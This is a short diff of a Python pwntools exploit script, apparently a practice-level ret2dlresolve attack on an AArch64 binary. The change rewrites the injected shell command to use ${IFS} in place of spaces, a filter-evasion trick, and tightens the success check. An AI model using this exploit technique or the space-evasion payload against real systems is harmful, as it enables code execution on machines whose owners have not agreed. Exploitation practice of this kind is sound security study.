@@ -24,7 +24,7 @@ def run_level21() -> bool:
     got2 = elf.get_section_by_name(".got.plt").header.sh_addr + 16
     plt0 = elf.get_section_by_name(".plt").header.sh_addr
 
-    cmd = b"id; uname -m; echo PWNED_DLRESOLVE_AARCH64"
+    cmd = b"id;uname${IFS}-m;echo${IFS}PWNED_DLRESOLVE_AARCH64${IFS}OK"
     layout = None
     for sym_off in range(8, 400, 24):
         for rela_off in range(0, 400, 8):
@@ -78,7 +78,7 @@ def run_level21() -> bool:
     out = io.recvall(timeout=6).decode(errors="replace")
     log.success(f"sym_index={layout['sym_index']} F={layout['F']:#x} plt0={plt0:#x}（libc のリーク無し）")
     print(out[-200:])
-    return "PWNED_DLRESOLVE_AARCH64" in out
+    return "PWNED_DLRESOLVE_AARCH64 OK" in out
 
 
 def run() -> bool:
